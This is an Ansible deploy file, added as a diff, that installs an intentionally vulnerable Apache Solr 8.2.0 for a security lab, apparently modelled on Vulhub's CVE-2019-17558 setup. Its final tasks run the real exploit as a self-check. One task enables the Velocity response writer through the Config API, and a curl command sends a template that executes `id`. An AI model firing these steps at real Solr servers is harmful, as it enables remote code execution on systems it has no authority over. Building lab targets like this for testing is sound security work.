@@ -1,0 +1,268 @@
+---
+# Native (no-Docker) install + deploy of an intentionally vulnerable Apache Solr
+# {{ solr_version }} (CVE-2019-17558: Velocity template injection via the Config
+# API → RCE). Native equivalent of Vulhub's solr/CVE-2019-17558 container
+# (vulhub/solr:8.2.0).
+#
+# Unlike the Tomcat role, there is NO install-time config edit that "arms" the
+# vuln: stock Solr 8.2.0 is already vulnerable. CVE-2019-17558 lets the runtime
+# Config API register the VelocityResponseWriter with
+# params.resource.loader.enabled=true, after which a request parameter can supply
+# an arbitrary Velocity template that Solr renders — and Velocity templates can
+# reach java.lang.Runtime, so rendering one runs commands. The only install-time
+# preconditions are therefore (1) the vulnerable version and (2) at least one core
+# to exist (the /solr/<core>/config + /select endpoints resolve per-core). The
+# enabling Config-API call is part of the exploit, so it is done in the
+# ground-truth self-check at the end, not baked into the deploy.
+
+# ---------------------------------------------------------------------------
+# Java runtime + fetch tools
+# ---------------------------------------------------------------------------
+- name: Install the JRE/JDK and fetch tools
+  become: true
+  ansible.builtin.apt:
+    name:
+      - openjdk-11-jdk-headless
+      - wget
+      - tar
+      - curl
+      - lsof
+    state: present
+    update_cache: true
+
+- name: Discover JAVA_HOME from the installed java
+  ansible.builtin.command:
+    cmd: bash -c "dirname $(dirname $(readlink -f $(command -v java)))"
+  register: java_home_cmd
+  changed_when: false
+
+- name: Record JAVA_HOME
+  ansible.builtin.set_fact:
+    java_home: "{{ java_home_cmd.stdout }}"
+
+# ---------------------------------------------------------------------------
+# Service account
+# ---------------------------------------------------------------------------
+- name: Create the unprivileged solr system user
+  become: true
+  ansible.builtin.user:
+    name: "{{ solr_user }}"
+    system: true
+    shell: /usr/sbin/nologin
+    home: "{{ solr_home }}"
+    create_home: false
+
+# ---------------------------------------------------------------------------
+# Install Solr {{ solr_version }} from the Apache archive
+# ---------------------------------------------------------------------------
+- name: Check whether Solr is already installed
+  ansible.builtin.stat:
+    path: "{{ solr_home }}/bin/solr"
+  register: solr_installed
+
+- name: Ensure the source directory exists
+  become: true
+  ansible.builtin.file:
+    path: "{{ src_dir }}"
+    state: directory
+    mode: "0755"
+  when: not solr_installed.stat.exists
+
+- name: Download the Solr {{ solr_version }} tarball
+  become: true
+  ansible.builtin.get_url:
+    url: "{{ solr_src_url }}"
+    dest: "{{ src_dir }}/solr-{{ solr_version }}.tgz"
+    mode: "0644"
+  when: not solr_installed.stat.exists
+
+- name: Unpack the Solr tarball
+  become: true
+  ansible.builtin.unarchive:
+    src: "{{ src_dir }}/solr-{{ solr_version }}.tgz"
+    dest: "{{ src_dir }}"
+    remote_src: true
+    creates: "{{ src_dir }}/solr-{{ solr_version }}/bin/solr"
+  when: not solr_installed.stat.exists
+
+- name: Ensure the install directory exists
+  become: true
+  ansible.builtin.file:
+    path: "{{ solr_home }}"
+    state: directory
+    mode: "0755"
+  when: not solr_installed.stat.exists
+
+- name: Move the unpacked Solr into place
+  become: true
+  ansible.builtin.command:
+    cmd: "cp -a {{ src_dir }}/solr-{{ solr_version }}/. {{ solr_home }}/"
+    creates: "{{ solr_home }}/bin/solr"
+  when: not solr_installed.stat.exists
+
+# ---------------------------------------------------------------------------
+# Assert the installed Solr is ACTUALLY the vulnerable 8.2.0 line (version-pin
+# rule). `bin/solr version` prints the version string.
+# ---------------------------------------------------------------------------
+- name: Read the installed Solr version
+  become: true
+  ansible.builtin.command:
+    cmd: "{{ solr_home }}/bin/solr version"
+  environment:
+    JAVA_HOME: "{{ java_home }}"
+  register: solr_version_out
+  changed_when: false
+
+- name: Fail if the installed Solr is not {{ solr_version }}
+  ansible.builtin.assert:
+    that:
+      - "solr_version in solr_version_out.stdout"
+    fail_msg: >-
+      Installed Solr is not {{ solr_version }} (got: {{ solr_version_out.stdout_lines }}).
+      CVE-2019-17558 was fixed after 8.3.1, so pin a vulnerable line (8.2.0).
+    success_msg: "Confirmed: Apache Solr {{ solr_version }} is installed."
+
+# ---------------------------------------------------------------------------
+# Ownership + systemd unit
+# ---------------------------------------------------------------------------
+- name: Give the solr user ownership of the install
+  become: true
+  ansible.builtin.file:
+    path: "{{ solr_home }}"
+    owner: "{{ solr_user }}"
+    group: "{{ solr_user }}"
+    recurse: true
+
+- name: Install the solr-vuln systemd unit
+  become: true
+  ansible.builtin.template:
+    src: solr-vuln.service.j2
+    dest: /etc/systemd/system/solr-vuln.service
+    mode: "0644"
+  notify: restart solr-vuln
+
+# Reload units + enable, but do NOT start here — the restart handler below is the
+# single thing that brings Solr up. Starting here as well would race the handler's
+# restart (two JVMs → port 8983 BindException), the same failure mode as Tomcat.
+- name: Reload systemd and enable solr-vuln
+  become: true
+  ansible.builtin.systemd:
+    name: solr-vuln.service
+    enabled: true
+    daemon_reload: true
+
+# Fire the restart handler now (the unit change queued it). On a fresh deploy the
+# unit is inactive, so "restarted" simply starts it once.
+- name: Bring Solr up before creating the core
+  ansible.builtin.meta: flush_handlers
+
+# Idempotent safety net: on a re-run where nothing changed (so no handler fired),
+# make sure the service is running. `state: started` is a no-op when it is already
+# active, so this never races a second JVM.
+- name: Ensure solr-vuln is running
+  become: true
+  ansible.builtin.systemd:
+    name: solr-vuln.service
+    state: started
+
+- name: Wait for Solr to answer on :{{ listen_port }}
+  ansible.builtin.uri:
+    url: "http://127.0.0.1:{{ listen_port }}/solr/admin/cores?wt=json"
+    status_code: 200
+  register: solr_up
+  retries: 30
+  delay: 2
+  until: solr_up.status == 200
+
+# ---------------------------------------------------------------------------
+# Create the core the exploit targets. A core is a precondition for the vuln
+# (the /solr/<core>/config + /select endpoints are per-core). Created as the solr
+# user via `runuser` so the core's files are owned by the running server, and
+# guarded on the cores API so re-runs do not recreate it.
+# ---------------------------------------------------------------------------
+- name: Check whether the {{ solr_core }} core already exists
+  ansible.builtin.uri:
+    url: "http://127.0.0.1:{{ listen_port }}/solr/admin/cores?wt=json"
+    return_content: true
+  register: cores_json
+  changed_when: false
+
+- name: Create the {{ solr_core }} core
+  become: true
+  ansible.builtin.command:
+    argv:
+      - runuser
+      - -u
+      - "{{ solr_user }}"
+      - --
+      - "{{ solr_home }}/bin/solr"
+      - create
+      - -c
+      - "{{ solr_core }}"
+      - -p
+      - "{{ listen_port }}"
+  environment:
+    JAVA_HOME: "{{ java_home }}"
+  when: "solr_core not in (cores_json.json.status | default({}))"
+  register: core_create
+  changed_when: "'Created new core' in core_create.stdout or core_create.rc == 0"
+
+# ---------------------------------------------------------------------------
+# Ground-truth check: fire the real CVE-2019-17558 exploit at deploy time.
+#   Step A (exploit): enable the Velocity response writer via the Config API.
+#   Step B (exploit): request a Velocity template that exec()s `id`.
+# A vulnerable Solr renders the template and returns the command output → `uid=`.
+# ---------------------------------------------------------------------------
+- name: Enable the Velocity response writer via the Config API (exploit step 2)
+  ansible.builtin.uri:
+    url: "http://127.0.0.1:{{ listen_port }}/solr/{{ solr_core }}/config"
+    method: POST
+    body_format: json
+    body:
+      update-queryresponsewriter:
+        startup: lazy
+        name: velocity
+        class: solr.VelocityResponseWriter
+        template.base.dir: ""
+        solr.resource.loader.enabled: "true"
+        params.resource.loader.enabled: "true"
+    status_code: 200
+  changed_when: false
+
+- name: Trigger the Velocity SSTI to run `id` (ground-truth RCE proof)
+  become: true
+  ansible.builtin.command:
+    argv:
+      - curl
+      - -s
+      - --max-time
+      - "25"
+      - -G
+      - "http://127.0.0.1:{{ listen_port }}/solr/{{ solr_core }}/select"
+      - --data-urlencode
+      - "q=1"
+      - --data
+      - "wt=velocity"
+      - --data
+      - "v.template=custom"
+      - --data-urlencode
+      - "v.template.custom={{ velocity_rce_template }}"
+  register: cve_check
+  changed_when: false
+  failed_when: false
+
+- name: Assert the SSTI returned command output (uid=...)
+  ansible.builtin.assert:
+    that:
+      - "'uid=' in cve_check.stdout"
+    success_msg: >-
+      Confirmed: Solr {{ solr_version }} CVE-2019-17558 RCE is live on :{{ listen_port }}
+      (enabled the Velocity writer on core {{ solr_core }}, then the SSTI template ran `id`).
+    fail_msg: >-
+      Expected `uid=` from the Velocity SSTI but did not get it. Suspect: the
+      Velocity writer was not enabled (Config API rejected the update), the core
+      {{ solr_core }} is missing, or this Solr line is patched (>8.3.1).
+
+- name: Show the RCE proof for the operator
+  ansible.builtin.debug:
+    var: cve_check.stdout_lines
